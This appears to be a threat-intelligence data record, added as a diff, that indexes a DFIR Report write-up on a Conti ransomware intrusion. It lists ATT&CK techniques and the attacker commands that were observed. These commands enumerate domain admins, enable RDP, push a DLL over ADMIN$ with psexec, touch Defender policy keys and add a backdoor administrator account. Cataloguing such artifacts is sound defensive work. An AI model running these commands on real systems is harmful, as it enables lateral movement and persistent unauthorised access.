@@ -1,0 +1,267 @@
+{
+ "id": "2021-05-12-dfir-report-conti-ransomware",
+ "source": "dfir-report",
+ "sourceName": "The DFIR Report",
+ "title": "Conti Ransomware",
+ "url": "https://thedfirreport.com/2021/05/12/conti-ransomware/",
+ "published": "2021-05-12",
+ "summary": "Introduction First seen in May 2020, Conti ransomware has quickly become one of the most common ransomware variants, according to Coveware. As per Coveware’s Quarterly Ransomware Report (Q1 2021), Conti has the 2nd highest market share after Sodinokibi, which we wrote about here. In April, we saw a threat actor go from an initial IcedID […]",
+ "techniques": [
+  "T1059",
+  "T1090.002",
+  "T1021.001",
+  "T1003",
+  "T1550.002",
+  "T1569.002",
+  "T1021.002",
+  "T1486",
+  "T1033",
+  "T1069",
+  "T1071",
+  "T1055",
+  "T1484",
+  "T1134",
+  "T1136",
+  "T1018",
+  "T1046",
+  "T1087.002",
+  "T1562"
+ ],
+ "cves": [],
+ "queries": [
+  {
+   "language": "YARA",
+   "title": "Sigma Rule Converter for SIEMs and EDRs: https://uncoder.io/",
+   "tables": []
+  }
+ ],
+ "artifacts": [
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "rundll32.exe \"C:\\Users\\REDACTED\\AppData\\Local\\Temp\\rate_x32.dat\",update /i:\"LaborBetray\\license.dat\"",
+   "program": "rundll32.exe",
+   "section": "Initial Access"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net config workstation",
+   "program": "net.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "nltest /domain_trusts /all_trusts",
+   "program": "nltest.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net view /all /domain",
+   "program": "net.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /C whoami /groups",
+   "program": "cmd.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /C query session",
+   "program": "cmd.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /C dir %HOMEDRIVE%%HOMEPATH%",
+   "program": "cmd.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /C nltest /domain_trusts",
+   "program": "cmd.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /C nltest /dclist:",
+   "program": "cmd.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /C net group \"Enterprise admins\" /domain",
+   "program": "cmd.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /C net group \"Domain admins\" /domain",
+   "program": "cmd.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /C dsquery subnet -limit 0",
+   "program": "cmd.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Windows\\System32\\cmd.exe",
+   "section": "Privilege Escalation"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Windows\\System32\\runonce.exe",
+   "section": "Privilege Escalation"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Windows\\system32\\services.exe",
+   "section": "Lateral Movement"
+  },
+  {
+   "kind": "registry",
+   "platform": "windows",
+   "raw": "HKLM\\System\\CurrentControlSet\\Services\\d8d6deb\\ImagePath",
+   "section": "Lateral Movement"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /C reg add \"hklm\\system\\currentControlSet\\Control\\Terminal Server\" /v \"fDenyTSConnections\" /t REG_DWORD /d 0x0 /f",
+   "program": "cmd.exe",
+   "section": "Lateral Movement"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /C netsh firewall set service type = remotedesktop mode = enable",
+   "program": "cmd.exe",
+   "section": "Lateral Movement"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /C netsh firewall set rule group=\"remote desktop\" new enable=Yes",
+   "program": "cmd.exe",
+   "section": "Lateral Movement"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /C netsh advfirewall set rule group=\"remote desktop\" new enable=Yes",
+   "program": "cmd.exe",
+   "section": "Lateral Movement"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /C copy 192145.dll \\\\<INTERNAL_IP>\\ADMIN$ /Y /Z",
+   "program": "cmd.exe",
+   "section": "Lateral Movement"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "psexec.exe -accepteula -d -s \\\\<INTERNAL_IP> rundll32.exe C:\\windows\\192145.dll,StartW",
+   "program": "psexec.exe",
+   "section": "Lateral Movement"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Windows\\System32\\dllhost.exe",
+   "section": "Defense Evasion"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "C:\\Windows\\system32\\cmd.exe /C gpupdate /force",
+   "program": "cmd.exe",
+   "section": "Defense Evasion"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Users\\USER\\AppData\\Local\\Temp\\icju1.exe",
+   "section": "Defense Evasion"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "\"rundll32.exe\" c:\\windows\\192145.dll,StartW",
+   "program": "rundll32.exe",
+   "section": "Defense Evasion"
+  },
+  {
+   "kind": "registry",
+   "platform": "windows",
+   "raw": "HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows Defender\\DisableAntiSpyware",
+   "section": "Defense Evasion"
+  },
+  {
+   "kind": "registry",
+   "platform": "windows",
+   "raw": "HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows Defender\\Real-Time Protection",
+   "section": "Defense Evasion"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "NET STOP \"redacted\"",
+   "program": "net.exe",
+   "section": "Defense Evasion"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net user /add /Y nuuser 7HeC00l3stP@ssw0rd",
+   "program": "net.exe",
+   "section": "Persistence"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net localgroup administrators nuuser /add",
+   "program": "net.exe",
+   "section": "Persistence"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Windows\\system32\\lsass.exe",
+   "section": "Credential Access"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Windows\\SYSTEM32\\ntdll.dll",
+   "section": "Credential Access"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Windows\\System32\\KERNELBASE.dll",
+   "section": "Credential Access"
+  }
+ ]
+}
